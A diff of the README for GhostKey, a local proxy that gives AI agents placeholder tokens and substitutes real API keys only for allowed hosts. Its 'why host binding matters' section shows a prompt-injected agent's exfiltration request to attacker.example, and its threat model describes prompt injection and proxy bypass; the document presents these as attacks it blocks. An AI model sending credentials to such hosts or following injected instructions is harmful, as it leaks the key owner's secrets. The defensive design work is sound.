@@ -1,259 +1,247 @@
 # GhostKey
 
-Your AI agent knows your API keys. It logs them, echoes them, and could be tricked into leaking them. GhostKey ensures it never had them in the first place.
+Your AI agent knows your API keys. It logs them, echoes them, and can be tricked into sending them somewhere they shouldn't go. GhostKey makes sure it never had them in the first place.
 
-**Tagline:** *Agents send the ghost. Servers get the key.*
+*Agents send the ghost. Servers get the key.*
+
+The agent is given a placeholder like `GHOST::openai-prod`. GhostKey, a local proxy, swaps in the real key on the way out, but only for the hosts that key belongs to. Everywhere else, the placeholder is worthless.
+
+Site: **https://ghostkey.pune411.workers.dev**
 
 ---
 
 ## Status
 
-GhostKey is **promising but not yet production-ready for shared infrastructure or regulated environments**.
+GhostKey is **ready for a single-user workstation or a small team's dev machines**. It is not yet hardened for shared, multi-tenant infrastructure or audited for regulated environments.
 
-What is verified today:
+Verified today:
 
-- The Go test suite passes (`go test ./...`).
-- Core local workflows exist: TLS MITM proxying, ghost-token rewriting, file/env vault backends, audit logging, service helpers, and credential scanning.
+- `go test -race ./...` passes, including end-to-end tests for exfiltration blocking, response scrubbing, streaming, tunneling and the audit hash chain.
+- Tested live against real HTTPS services (httpbin.org, example.com) through the proxy.
 
-What still keeps it out of a production-ready claim:
-
-- The current release is best suited to a **single-user workstation or small internal setup**, not a hardened multi-tenant deployment.
-- Only the **`file`** and **`env`** vault backends are implemented. The config examples still mention `hashicorp`, but there is no HashiCorp Vault backend in the code.
-- HTTPS interception is limited to the current HTTP/1.1 proxy path; gRPC, WebSockets, and broader protocol coverage are not implemented.
-- `ghostkey wrap` can now infer common provider env vars from configured ghost tokens, but protocol coverage and deployment hardening are still incomplete.
-- CA trust, process trust, workstation hardening, and local file protection remain operational requirements outside the binary itself.
-
-This README is written to match the current implementation rather than the intended future state.
+Still to do: a HashiCorp Vault backend, HTTP/2 and WebSocket interception, and an external security audit.
 
 ---
 
-## The Problem
-
-AI agents run with your API keys in their environment. When they make requests, those keys travel through the agent's context window, logs, debug output, and error traces. A single prompt injection, jailbreak, or context exfiltration exposes every secret the agent possesses.
-
-GhostKey fixes this at the network layer. The agent is given a fake placeholder token (`GHOST::openai-prod`). GhostKey intercepts every outbound request and silently replaces the placeholder with the real secret before the packet reaches the server — without the agent ever knowing.
-
----
-
-## Quick Start
+## Quick start
 
 ```bash
-# Install via Homebrew tap
 brew tap jhaji2911/ghostkey https://github.com/jhaji2911/ghostkey
 brew install ghostkey
+# or: go install github.com/jhaji2911/ghostkey/cmd/ghostkey@latest
 
-# or: install from source
-go install github.com/jhaji2911/ghostkey/cmd/ghostkey@latest
+ghostkey init                       # config, secrets file and local CA in ~/.ghostkey
+ghostkey ca install                 # trust the local CA (one time)
+ghostkey vault add GHOST::openai    # hidden prompt for the real key; bound to api.openai.com
+ghostkey start                      # in another terminal
+ghostkey wrap -- python agent.py    # runs the agent with OPENAI_API_KEY=GHOST::openai
+```
 
-# Bootstrap config, secrets, and the local CA in ~/.ghostkey
-ghostkey init
+Tokens named after a known provider are bound to that provider's hosts automatically. For anything else, say where it may go:
 
-# Trust the CA (one-time setup, after the CA exists)
+```bash
+ghostkey vault add GHOST::billing --host api.billing.example.com
+ghostkey policy                     # shows where every token may be redeemed
+```
+
+---
+
+## How it works
+
+```
+ agent ──GHOST::openai-prod──▶ GhostKey ──sk-proj-…──▶ api.openai.com     ✓ bound host, header, HTTPS
+                                  │
+                                  ├──── GHOST::openai-prod ──▶ evil.example   ✗ 403, logged
+                                  │
+                                  └──── anything else ──▶ opaque TLS tunnel (never decrypted)
+```
+
+1. **Ghost tokens.** Each real credential gets a placeholder. The agent's environment, context window and logs only ever contain the placeholder.
+2. **Bound to hosts.** Every token has a policy: the hosts it may be sent to, the parts of a request it may appear in (header by default), and HTTPS only. A token with no policy is never injected. GhostKey fails closed.
+3. **Only bound hosts are decrypted.** GhostKey intercepts TLS only for hosts some token is bound to. All other traffic passes through as an untouched tunnel, so GhostKey never sees it and certificate-pinned apps keep working.
+4. **Responses are scrubbed.** If a server echoes the real key back (some APIs do, in error messages), GhostKey replaces it with the ghost token before the agent reads it. This works on streamed responses too, without buffering them.
+5. **Hash-chained audit log.** Every injection, block and scrub is written to NDJSON. Each line carries a SHA-256 of itself and of the line before, so `ghostkey audit verify` detects edited, deleted or reordered lines. Real values never appear in the log.
+
+---
+
+## Why host binding matters
+
+A placeholder alone isn't enough. If the proxy swaps `GHOST::openai-prod` for the real key on *any* request, a prompt-injected agent only has to send the placeholder to an attacker's server, and the proxy delivers the real key for it:
+
+```
+GET https://attacker.example/?k=GHOST::openai-prod
+```
+
+GhostKey refuses that request with a 403 and records it:
+
+```json
+{"error":{"type":"ghostkey_blocked","message":"GhostKey refused to send GHOST::openai-prod to attacker.example: host is not in the token's policy."}}
+```
+
+The same goes for smuggling a token into a request body that an API might echo back, or sending it over plain HTTP.
+
+By default, hosts no token is bound to are tunneled, so an attempt to send a ghost token there is simply useless: the placeholder goes out, not the key. Set `proxy.inspect_all: true` to decrypt every host as well, so those attempts are caught, blocked and logged. That's a useful signal that an agent has been prompt-injected.
+
+---
+
+## Policies
+
+Built-in presets (by the first part of the token name):
+
+| Token name | Hosts |
+|---|---|
+| `GHOST::openai…` | api.openai.com |
+| `GHOST::anthropic…` | api.anthropic.com |
+| `GHOST::github…` | api.github.com, uploads.github.com, github.com |
+| `GHOST::gemini…` | generativelanguage.googleapis.com (header or `?key=`) |
+| `GHOST::huggingface…`, `GHOST::hf…` | huggingface.co, router.huggingface.co, api-inference.huggingface.co |
+| `GHOST::stripe…` | api.stripe.com |
+| `GHOST::groq…`, `mistral…`, `deepseek…`, `openrouter…`, `together…`, `cohere…`, `perplexity…`, `xai…`, `fireworks…`, `replicate…`, `elevenlabs…` | that provider's API host |
+
+Explicit policies override presets. In `~/.ghostkey/secrets.yaml` (written by `ghostkey vault add --host`):
+
+```yaml
+mappings:
+  GHOST::billing: "real-key-here"
+policies:
+  GHOST::billing:
+    hosts: [api.billing.example.com]   # or *.billing.example.com for subdomains
+    in: [header]                       # header, query, body, path
+    allow_http: false
+```
+
+Or in `ghostkey.yaml`, for the `env` backend:
+
+```yaml
+tokens:
+  - ghost: GHOST::billing
+    hosts: [api.billing.example.com]
+```
+
+---
+
+## Hardening the local CA
+
+GhostKey decrypts bound hosts with a CA that lives in `~/.ghostkey`. By default that CA could sign for any site, so anyone who steals `ca.key` could impersonate any website to this machine. Limit it:
+
+```bash
+ghostkey ca regen --constrain    # CA may only sign for the hosts your tokens are bound to
 ghostkey ca install
-
-# Add a credential mapping to the configured secrets file
-ghostkey vault add -c ~/.ghostkey/ghostkey.yaml GHOST::openai
-# Enter real token twice when prompted
-
-# Start the proxy with the explicit config file
-ghostkey start -c ~/.ghostkey/ghostkey.yaml
-
-# In another terminal: run your agent through GhostKey
-# For common providers like OpenAI and Anthropic, wrap infers env vars automatically.
-ghostkey wrap -c ~/.ghostkey/ghostkey.yaml --port 9876 -- python your_agent.py
 ```
 
-The agent's logs, context window, and memory only ever contain `GHOST::openai`. The OpenAI API receives the real `sk-...` token.
-
----
-
-## Architecture
-
-```
-┌──────────────────────────────────────────────────────────────┐
-│  AI Agent Process                                            │
-│  ENV: OPENAI_API_KEY=GHOST::openai-prod                     │
-│       HTTPS_PROXY=http://localhost:9876                      │
-│                            │                                 │
-│                            ▼                                 │
-│         ┌─────────────────────────────┐                      │
-│         │   GhostKey Proxy (port 9876)│                      │
-│         │                             │                      │
-│         │  1. Terminate TLS (MITM CA) │                      │
-│         │  2. Find GHOST:: tokens     │                      │
-│         │  3. Lookup real credential  │                      │
-│         │  4. Rewrite in-place        │                      │
-│         │  5. Re-establish TLS to     │                      │
-│         │     upstream server         │                      │
-│         └─────────────────────────────┘                      │
-│                            │                                 │
-│                            ▼                                 │
-│              api.openai.com / github.com / etc               │
-└──────────────────────────────────────────────────────────────┘
-```
-
----
-
-## How It Works
-
-GhostKey is a **transparent MITM proxy** with TLS interception:
-
-1. **Ghost tokens** — You assign a placeholder like `GHOST::openai-prod` to each real credential. The agent only ever sees this value.
-2. **TLS interception** — GhostKey generates a self-signed CA. Install it once with `ghostkey ca install`. GhostKey dynamically signs leaf certs per-hostname, decrypts HTTPS traffic, rewrites tokens, and re-encrypts to the real upstream.
-3. **Vault** — Credentials live in a `secrets.yaml` file or in environment variables, depending on backend choice. The file backend hot-reloads on change — no restart needed during credential rotation.
-4. **Audit log** — Every substitution is recorded as tamper-evident NDJSON. Ghost tokens are logged; real tokens are never recorded anywhere.
-
----
-
-## Comparison
-
-| | Env Vars | GhostKey |
-|---|---|---|
-| Agent can echo credentials | ✅ Yes | ❌ Never |
-| Inspects HTTPS traffic | ❌ No | ✅ Yes (via MITM) |
-| Audit log of every API call | ❌ No | ✅ Yes |
-| Credential rotation without restart | ❌ No | ✅ Yes |
-| Works with any agent framework | ✅ Yes | ✅ Yes |
-| Single binary, no root daemon | ✅ Yes | ✅ Yes |
+The new CA carries critical X.509 name constraints, which browsers and TLS libraries enforce themselves. Re-run it after binding a token to a new host.
 
 ---
 
 ## Configuration
 
-Copy `configs/ghostkey.example.yaml` to `ghostkey.yaml`:
+`~/.ghostkey/ghostkey.yaml`:
 
 ```yaml
 proxy:
   listen_addr: "127.0.0.1:9876"
+  inspect_all: false      # true: decrypt every host and block stray ghost tokens
 
 vault:
-  backend: file
+  backend: file           # "file" or "env"
   file_path: "./secrets.yaml"
-  watch_file: true     # hot-reload on change
+  watch_file: true        # hot-reload credentials and policies on change
 
 audit:
   enabled: true
   file_path: "./ghostkey-audit.ndjson"
 ```
 
-Keep real credentials in `~/.ghostkey/secrets.yaml`:
-
-```yaml
-mappings:
-  "GHOST::openai-prod": "sk-proj-..."
-  "GHOST::github-ci": "ghp_..."
-  "GHOST::aws-dev": "AKIA..."
-```
-
-Supported vault backends in the current codebase:
-
-- `file` — YAML file containing `mappings:`
-- `env` — `mappings` map ghost tokens to environment variable names
-
-Not currently implemented:
-
-- `hashicorp`
-
 ---
 
-## CLI Reference
+## CLI reference
 
 ```
-ghostkey start [-c config] [--listen addr] [-v]    Start the proxy
-ghostkey init [--force]                            Bootstrap config and secrets in ~/.ghostkey
-ghostkey wrap [--port 9876] -- <cmd> [args...]     Run command with proxy env vars injected
-ghostkey ca install                                Install CA to system trust store
-ghostkey ca uninstall                              Remove CA from trust store and disk
-ghostkey ca show                                   Print CA PEM to stdout
-ghostkey ca regen                                  Regenerate CA (invalidates leaf cache)
-ghostkey vault list [-c config]                    List ghost tokens (never real values)
-ghostkey vault add [-c config] <GHOST::name>       Add mapping (persists only with configured file backend)
-ghostkey vault revoke [-c config] <GHOST::name>    Remove a mapping from the active vault
-ghostkey audit tail [-c config]                    Stream audit log (like tail -f)
-ghostkey audit stats [-c config]                   Summary statistics
-ghostkey scan [path]                               Scan directory for exposed credentials
-ghostkey service install [-c config]               Register as login service (launchd/systemd --user)
-ghostkey service uninstall                         Remove service registration
-ghostkey service status                            Show service status
-ghostkey service logs                              Tail service log
-ghostkey check [-c config]                         Verify config + CA + vault
-ghostkey doctor [-c config]                        Installation health check
-ghostkey version                                   Print version
+ghostkey init [--force]                               Bootstrap config, secrets and CA in ~/.ghostkey
+ghostkey start [-c config] [--listen addr] [-v]       Start the proxy
+ghostkey wrap [--port 9876] -- <cmd> [args...]        Run a command with proxy and ghost env vars set
+ghostkey vault add <GHOST::name> [--host h] [--in p]  Add a credential and where it may be sent
+ghostkey vault list | revoke <GHOST::name>            List or remove credentials (real values never shown)
+ghostkey policy                                       Show where each token may be redeemed
+ghostkey audit tail | stats                           Stream or summarise the audit log
+ghostkey audit verify [file]                          Check the audit log's hash chain
+ghostkey ca install | uninstall | show                Manage trust of the local CA
+ghostkey ca regen [--constrain]                       New CA, optionally limited to bound hosts
+ghostkey scan [path]                                  Find real credentials in files and offer to replace them
+ghostkey service install | uninstall | status | logs  Run as a login service (launchd / systemd --user)
+ghostkey doctor | check                               Health checks: CA, trust, proxy, policies, audit chain
+ghostkey version
 ```
 
 ---
 
-## Operational Notes
-
-- `ghostkey init` writes GhostKey-managed state to `~/.ghostkey`.
-- `ghostkey wrap` auto-infers common provider env vars such as `OPENAI_API_KEY`, `ANTHROPIC_API_KEY`, `GITHUB_TOKEN`, `HF_TOKEN`, and `STRIPE_API_KEY` when their ghost tokens exist in configured vault.
-- Use `ghostkey wrap --env OPENAI_API_KEY=GHOST::openai -- <cmd>` when you want explicit control over injected application env vars.
-- `ghostkey ca install` requires the GhostKey CA to already exist. Running `ghostkey start` once is enough to generate it.
-- `ghostkey init` can create `ghostkey.yaml`, `secrets.yaml`, and local CA in one step.
-- Service management is implemented for macOS (`launchd`) and Linux (`systemd --user`). Windows binaries exist, but service helpers are not implemented here.
-- The audit log stores ghost tokens and metadata only; file permissions still matter because request metadata may be sensitive.
-- With the file backend, `ghostkey vault add` and `ghostkey vault revoke` now persist directly to `secrets.yaml`.
-
----
-
-## Threat Model
+## Threat model
 
 **GhostKey protects against:**
 
-- **Prompt injection / jailbreak** — The agent can only echo the ghost token (`GHOST::openai-prod`), never the real secret.
-- **Log leakage** — Agent logs, debug output, and observability pipelines only ever see ghost tokens.
-- **Context window exfiltration** — If the model's context is stolen or the provider is compromised, no real credentials are exposed.
-- **Accidental credential commits** — Developers hardcode ghost tokens in configs; real secrets live only in `secrets.yaml`.
+- **Prompt injection and jailbreaks.** The agent can only reveal a placeholder. Sending the placeholder anywhere but its bound hosts gets nothing.
+- **Key exfiltration through the proxy.** A token is never redeemed for an unbound host, in a disallowed part of a request, or over plain HTTP.
+- **Echoed credentials.** Keys reflected back by a server are scrubbed before the agent reads them.
+- **Log and context leakage.** Agent logs, traces and model context only ever contain placeholders.
+- **Accidental commits.** Code and config hold ghost tokens; real values live in `secrets.yaml` (`ghostkey scan` finds and migrates existing ones).
 
-**GhostKey does NOT protect against:**
+**GhostKey does not protect against:**
 
-- An attacker with OS-level access to the GhostKey process itself (they can read process memory).
+- Someone with OS-level access to the GhostKey process or `~/.ghostkey` (they can read the real keys).
 - A compromised GhostKey binary.
-- Network-level attackers who can intercept the re-encrypted upstream TLS (use mTLS for that).
+- An agent that misuses a key *at its own provider*: GhostKey decides where a key may go, not what it may do there. Use scoped, least-privilege keys.
+- An agent that bypasses the proxy by ignoring `HTTPS_PROXY`. Run untrusted agents in a sandbox whose only route out is GhostKey.
 
 ---
 
-## Known Limitations
+## Known limitations
 
-- **CA installation required** — One-time setup: `ghostkey ca install`. Firefox requires a manual import.
-- **Not a process isolation boundary** — If an attacker can inspect the GhostKey process or host, they can still recover real credentials.
-- **Backends are limited** — Only `file` and `env` backends are implemented in this release.
-- **Large streaming responses** — Response bodies over 10MB are not inspected for echoed tokens (to avoid unbounded memory use).
-- **HTTP/2 push** — Not supported; proxied connections use HTTP/1.1.
-- **Protocol coverage is incomplete** — gRPC and WebSocket traffic are not supported.
-- **OS-level attackers** — Anyone with access to the GhostKey process can extract real credentials from its memory.
+- **One-time CA install.** Firefox and some runtimes (Node with its own CA bundle, Java) need the CA added separately.
+- **HTTP/1.1 only on intercepted hosts.** HTTP/2, gRPC and WebSockets to bound hosts are not supported yet. Tunneled hosts are unaffected.
+- **Request bodies over 10 MB** are not scanned for ghost tokens.
+- **Response encodings.** GhostKey asks upstream for uncompressed responses and handles gzip. Other encodings are passed through unscrubbed.
+- **Truncation.** The hash chain detects edits, deletions and reordering, but not the end of the file being cut off. Keep the last hash (`ghostkey audit verify` prints it) somewhere else if that matters.
+- **Backends.** `file` and `env` only.
 
 ---
 
-## Comparison with Alternatives
+## Comparison
 
-| Tool | Approach | Gap |
-|---|---|---|
-| **Vault Agent sidecar** | Dynamic secrets injection | Does not intercept/inspect HTTP traffic; agent still holds real tokens |
-| **mitmproxy** | General HTTPS proxy | No credential-aware rewriting; manual setup per request |
-| **Environment variables** | Direct secret exposure | Agent possesses the real credential; logs and context leak it |
-| **GhostKey** | Transparent token swap at network layer | Requires CA cert installation |
+| | Env vars | Generic MITM proxy | Token-swap proxy without binding | GhostKey |
+|---|---|---|---|---|
+| Agent holds the real key | Yes | Yes | No | No |
+| Placeholder sent to attacker gets the key | n/a | n/a | **Yes** | No: 403 + logged |
+| Echoed keys hidden from the agent | No | No | Varies | Yes, streaming |
+| Non-API traffic decrypted | No | Yes | Usually | No: tunneled |
+| Tamper-evident audit | No | No | Rarely | Yes: hash chain |
 
 ---
 
 ## Changelog
 
+### v0.2.0: host binding and streaming scrubbing
+
+**Security fixes. Upgrade if you use an earlier version.**
+
+- **Ghost tokens were redeemed for any host.** Before v0.2.0, a prompt-injected agent could send a ghost token to any server and the proxy would substitute the real key. Every token is now bound to its hosts; anything else gets a 403 and an audit entry.
+- **Response "scrubbing" leaked keys to the agent.** Before v0.2.0, the response path replaced ghost tokens *with real keys*, so a server echoing a placeholder put the real key into the agent's context, and real keys echoed by a server were not removed. Responses now replace real keys with ghost tokens.
+- **The audit log was not tamper-evident** despite being described that way. It is now hash-chained, with `ghostkey audit verify`.
+
+New:
+
+- Token policies: hosts, request parts, HTTPS-only; presets for 18 providers; fail-closed for unknown tokens.
+- Only bound hosts are decrypted; everything else is an opaque tunnel. `proxy.inspect_all` to decrypt and police everything.
+- Streaming response scrubbing that catches keys split across chunks without buffering server-sent events.
+- `ghostkey policy`, `ghostkey audit verify`, `ghostkey vault add --host/--in/--allow-http`, `ghostkey ca regen --constrain`.
+- `ghostkey doctor` reports unbound tokens and the audit chain's state.
+- Fixed: bytes read ahead from an upstream connection were dropped between keep-alive requests.
+
 ### v0.1.4
 
-- `ghostkey wrap` — run any command with proxy env vars injected (no system proxy changes)
-- `ghostkey scan` — detect real credentials in a directory and replace them with ghost tokens
-- `ghostkey service` — register/unregister as a login service (launchd on macOS, systemd --user on Linux)
-- `ghostkey doctor` — full installation health check (CA trust, proxy, vault, service)
-- `ghostkey ca uninstall` — remove CA from system trust store and disk
-- Fixed module path (`github.com/jhaji2911/ghostkey`) so `go install` works correctly
+- `ghostkey wrap`, `ghostkey scan`, `ghostkey service`, `ghostkey doctor`, `ghostkey ca uninstall`
+- Fixed module path so `go install` works
 
-### v0.1.3 — Complete Rewrite in Go
+### v0.1.3: rewrite in Go
 
-- New name: **ghostkey** (was: agent-vault / ouroboros)
-- Full TLS MITM interception (fixes the critical gap in the original Rust/eBPF prototype)
-- Hot-reload credential rotation without proxy restart
-- Multi-agent credential isolation via ghost token namespacing
-- Structured audit log (NDJSON) — every interception recorded, real tokens never logged
-- Single static binary, no Rust nightly toolchain required
-- Cross-platform: Linux, macOS, Windows (amd64 + arm64)
-- `ghostkey` CLI with `vault`, `ca`, and `audit` subcommands
+- Full TLS interception (fixes the HTTPS gap in the original Rust/eBPF prototype, [Ouroboros](https://github.com/jhaji2911/ouroboros))
+- Hot-reload credential rotation, NDJSON audit log, single static binary for Linux, macOS and Windows
